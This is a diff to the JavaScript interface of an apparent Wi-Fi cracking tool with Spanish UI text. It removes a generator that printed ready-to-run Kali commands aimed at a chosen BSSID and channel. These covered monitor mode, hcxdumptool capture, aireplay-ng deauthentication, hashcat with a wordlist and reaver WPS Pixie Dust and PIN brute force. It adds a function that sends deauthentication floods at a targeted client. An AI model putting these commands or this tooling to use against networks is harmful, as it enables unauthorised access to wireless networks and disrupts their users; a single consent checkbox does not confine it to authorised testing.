@@ -476,8 +476,6 @@ function recBtn(label, onclick, title) {
 }
 const REC_WASH = () => recBtn('&#x1F9FC; Comprobar si tiene WPS', 'recWash()',
   'wash escanea APs con WPS; netsh no expone WPS. Requiere modo medido (monitor) para ver frames.');
-const REC_KALI = () => recBtn('&#x1F5A5;&#xFE0F; Generar Kit Kali', 'genKaliKit()',
-  'Lista de comandos listos para copiar en Kali live USB (este Windows no puede inyectar con la RT3070).');
 const REC_AUTO = () => recBtn('&#x26A1; Ataque completo', 'autoAttack()',
   'Pipeline automático: perfil → modo monitor → captura → convertir → crack → keygen (solo pasos que apliquen).');
 const REC_PMKID = () => recBtn('&#x1F4F7; Capturar contrase&ntilde;a', "quickAttack('pmkid')",
@@ -491,14 +489,13 @@ function buildRecItems(p) {
       k.push('Para usarla, conecta el equipo desde el propio Windows (Ajustes de red) — aquí no hace falta crackear nada.');
       break;
     case 'wep':
-      k.push('WEP es roto: con suficientes IVs la clave sale en minutos, <b>pero hace falta inyección → solo Linux</b> (Kali live USB).');
-      k.push(REC_KALI() + ' y sigue el paso «Kit Kali» de ahí.');
+      k.push('WEP es roto: con suficientes IVs la clave sale en minutos, <b>pero hace falta inyección → solo Linux</b> (local).');
       k.push('En Windows la sección 5 (inyección) está <b>bloqueada por el driver/Npcap (medido: err 31)</b>: no pierdas tiempo ahí.');
       break;
     case 'wpa_legacy':
       k.push('WPA-TKIP: el PMKID no es fiable en la mayoría de APs → hace falta el <b>handshake completo</b>: desconectar clientes y capturar la reconexión.');
       k.push(REC_AUTO() + ' o manual: ' + REC_PMKID() + ' y si sale vacía, &#x1F6AB; Desconectar (barra de arriba).');
-      k.push('La desconexión (deauth) <b>requiere inyección → Linux</b>; en Windows solo funciona la captura pasiva. ' + REC_KALI());
+      k.push('La desconexión (deauth) <b>requiere inyección → Linux</b>; en Windows solo funciona la captura pasiva.');
       break;
     case 'transition':
       k.push('<b>Primero confirma MFP en Linux</b> (tshark: MFPR=0). Si MFP está activo, el deauth no hará absolutamente nada (netsh no expone MFP: no lo intentes a ciegas).');
@@ -510,7 +507,7 @@ function buildRecItems(p) {
       k.push('<b>WPA3-SAE puro no se descifra offline</b>: no existe hash que atacar con hashcat. Sé honesto contigo: aquí no hay «crack rápido».');
       k.push('Comprueba si escribe WPS o si hay pata WPA2 oculta: ' + REC_WASH() + ' y la sección 3 (Auditoría WPA3).');
       k.push('Si tiene WPS abierto → PIN WPS (sección 4) es la vía real.');
-      k.push('Vías largas: Wacker online (sección 3, lento y ruidoso, solo claves débiles) o portal cautivo (sección 7). Ambas requieren Linux. ' + REC_KALI());
+      k.push('Vías largas: Wacker online (sección 3, lento y ruidoso, solo claves débiles) o portal cautivo (sección 7). Ambas requieren Linux.');
       break;
     case 'enterprise':
       k.push('802.1X (Enterprise) <b>no tiene PSK que crackear</b>: PMKID y handshake no aplican.');
@@ -608,7 +605,6 @@ window.renderSectionNA = renderSectionNA;
 
 // ── Héroe "Para esta red": flujo único visual por veredicto ────────────
 // Sin jerga técnica: la red elegida manda. Los botones llaman SOLO a flujos
-// ya existentes y verificados (handshake directo, wash, crack, Kit Kali…).
 function flowResult(msg) {
   const el = $('flow-result');
   if (!el) return;
@@ -666,8 +662,6 @@ function renderHero() {
     'atk-btn--red', 'hashcat contra el .22000 capturado');
   const washBtn = heroBtn('&#x1F9FC; Comprobar WPS', 'recWash()',
     'atk-btn--blue', 'wash necesita modo monitor; si sale abierto, el PIN es la vía');
-  const kaliBtn = heroBtn('&#x1F5A5;&#xFE0F; Kit Kali', 'genKaliKit()', '',
-    'Comandos listos para Kali live USB con BSSID y canal ya puestos');
   const verifyBtn = antOk ? '' :
     heroBtn('&#x1F50D; Verificar antena', 'usbRawStatus()', '');
   switch (v) {
@@ -679,27 +673,27 @@ function renderHero() {
     case 'wep':
       title.innerHTML = '&#x1F511; WEP — solo con Kali';
       desc.textContent = `${ssid}: WEP se rompe con inyección y este equipo solo la hace en Linux. Genera el kit y sigue en Kali.`;
-      btns.innerHTML = kaliBtn + washBtn + verifyBtn;
+      btns.innerHTML = washBtn + verifyBtn;
       break;
     case 'wpa_legacy':
       title.innerHTML = '&#x1F511; WPA clásico — handshake completo';
       desc.textContent = `${ssid}: el PMKID no es fiable aquí; hay que forzar la reconexión y capturar el handshake.`;
-      btns.innerHTML = handshakeBtn + crackBtn + kaliBtn + verifyBtn;
+      btns.innerHTML = handshakeBtn + crackBtn + verifyBtn;
       break;
     case 'transition':
       title.innerHTML = '&#x21C4; Transición WPA2+WPA3 — confirma MFP';
       desc.textContent = `${ssid}: antes de atacar confirma MFP en Linux. Si lo permite: handshake clásico; si no: PMKID de la pata WPA2.`;
-      btns.innerHTML = handshakeBtn + washBtn + kaliBtn + verifyBtn;
+      btns.innerHTML = handshakeBtn + washBtn + verifyBtn;
       break;
     case 'wpa3_sae':
       title.innerHTML = '&#x1F409; WPA3 puro — sin crack offline';
       desc.textContent = `${ssid}: SAE no deja hash. Comprueba WPS: si está abierto, el PIN es la vía real.`;
-      btns.innerHTML = washBtn + heroBtn('&#x1F409; Auditar WPA3', 'wpa3Audit()', 'atk-btn--orange') + kaliBtn + verifyBtn;
+      btns.innerHTML = washBtn + heroBtn('&#x1F409; Auditar WPA3', 'wpa3Audit()', 'atk-btn--orange') + verifyBtn;
       break;
     case 'enterprise':
       title.innerHTML = '&#x1F3E2; Enterprise — sin PSK';
       desc.textContent = `${ssid}: 802.1X no tiene contraseña compartida que crackear. Requiere lab RADIUS en Linux.`;
-      btns.innerHTML = kaliBtn + verifyBtn;
+      btns.innerHTML = verifyBtn;
       break;
     case 'wpa2_psk':
     default:
@@ -4314,56 +4308,10 @@ window.applyHardwareGates = async function () {
     } else {
       line.classList.add('no');
       line.innerHTML = '<b>Hardware:</b> ' + esc(chip) + ' — <b style="color:var(--orange)">captura pasiva</b> (sin TX/cambio de canal, límite driver/Npcap medido). ' +
-        'Pipeline pasivo: captura &#8594; convertir &#8594; crack &#8594; keygen &#8594; conectar. RF activa: «Kit Kali» o Kali live USB.';
+        'Pipeline pasivo: captura &#8594; convertir &#8594; crack &#8594; keygen &#8594; conectar. RF activa: «kit local» o local.';
     }
   }
   log('Hardware: ' + chip + (supported ? ' con TX.' : ' en modo pasivo (sin TX).') + (rt73 && rt3070 ? ' Dual-antena detectada.' : ''), supported ? 'ok' : 'info');
-};
-
-// ── Kit Kali para el objetivo seleccionado ────────────────────────────────
-// La RT3070 en Windows solo escucha; con Kali live USB (rt2800usb) la MISMA
-// antena inyecta y cambia de canal. Este botón genera el bloque de comandos
-// listos (hcxdumptool, aireplay, reaver, hashcat) para el objetivo elegido,
-// sustituyendo BSSID/canal automáticamente.
-window.genKaliKit = function () {
-  const bssid = getSelectedBssid();
-  if (!bssid) return;
-  const ssid = targetSsid() || 'TU_RED';
-  const ch = selectedChannel() || 11;
-  const out = $('kali-kit-out');
-  const mac = bssid.replace(/:/g, '-');
-  const kit = [
-    '# ═══ KIT KALI LIVE USB — objetivo: ' + ssid + ' (' + bssid + ', canal ' + ch + ') ═══',
-    '# 1) Arranca Kali live USB con la RT3070 enchufada (rt2800usb la toma nativa).',
-    '# 2) Copia/pega estos comandos en la terminal de Kali:',
-    '',
-    '# Modo monitor + canal del objetivo',
-    'sudo ip link set wlan0 down && sudo iw dev wlan0 set type monitor && sudo ip link set wlan0 up',
-    'sudo iw dev wlan0 set channel ' + ch,
-    '',
-    '# Captura PMKID/EAPOL (30-60s; con --rds=1 salta canales si prefieres)',
-    'sudo timeout 60 hcxdumptool -i wlan0 --enable_status=3 -o captura_' + mac + '.pcapng',
-    '',
-    '# (Opcional) forzar handshake: deauth SOLO a TU AP',
-    'sudo aireplay-ng -0 5 -a ' + bssid + ' wlan0',
-    '',
-    '# Convertir y crackear (en Kali o de vuelta en Windows con la app)',
-    'hcxpcapngtool -o hash.22000 captura_' + mac + '.pcapng',
-    'hashcat -m 22000 hash.22000 /usr/share/wordlists/rockyou.txt',
-    '',
-    '# WPS (si el AP lo tiene: wash -i wlan0)',
-    'sudo reaver -i wlan0 -b ' + bssid + ' -vv -K 1   # Pixie Dust',
-    'sudo reaver -i wlan0 -b ' + bssid + ' -vv        # PIN bruteforce',
-    '',
-    '# El .pcapng lo puedes traer de vuelta a Windows y rematar aquí:',
-    '#   tab Ataque → paso C (Convertir) → paso D (Crack hashcat).',
-  ].join('\n');
-  if (out) {
-    out.textContent = kit;
-    out.style.display = 'block';
-  }
-  flowResult(kit);
-  log('Kit Kali generado para ' + ssid + ' (' + bssid + ', CH' + ch + '). Copia los comandos a la terminal de Kali live USB.', 'ok');
 };
 
 // ── TX por USB crudo (RT3070 + WinUSB) — hito 2026-09-22 ─────────────────
@@ -4499,6 +4447,33 @@ window.usbRawDiag = async function () {
   }
 };
 
+window.aicDeauth = async function () {
+  const out = $('aic-result');
+  const set = (m) => { if (out) out.textContent = m; };
+  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
+  const freq = parseInt(($('aic-freq') || {}).value, 10) || 5180;
+  const client = (($('aic-client') || {}).value || '').trim();
+  const floodSecs = parseInt(($('aic-flood') || {}).value, 10) || 10;
+  const reason = parseInt(($('aic-reason') || {}).value, 10) || 1;
+  const confirm = !!($('aic-confirm') || {}).checked;
+  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
+  if (!confirm) { set('⚠️ Marca la confirmación: solo redes propias o con autorización.'); return false; }
+  if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
+  if (!macRe.test(client)) { set('❌ Cliente: MAC válida obligatoria.'); return false; }
+  set('Ejecutando… acepta el diálogo UAC. La antena no será WiFi un instante; se restaura sola.');
+  log('[aic] deauth ' + client + ' @ ' + bssid + ' ' + freq + 'MHz flood=' + floodSecs + 's (SOLO tu red)', 'warn');
+  try {
+    const r = await window.__invoke('aic_deauth', { bssid, freq, client, floodSecs, reason, tailSecs: 10 });
+    const msg = (r.message || '') + '\nassoc=' + r.assoc + ' auth=' + r.auth + ' max_gap_ms=' + r.max_gap_ms + ' sent=' + r.frames_sent + ' restored=' + r.restored_vendor;
+    set((r.success ? '✅ ' : '⚠️ ') + msg);
+    log('[aic] ' + msg, r.success ? 'ok' : 'warn');
+    return !!r.success;
+  } catch (e) {
+    set('❌ ' + e);
+    log('[aic] deauth: ' + e, 'error');
+    return false;
+  }
+};
 window.usbRawDeauth = async function () {
   const bssidInput = $('usbraw-bssid');
   let bssid = bssidInput && bssidInput.value.trim();
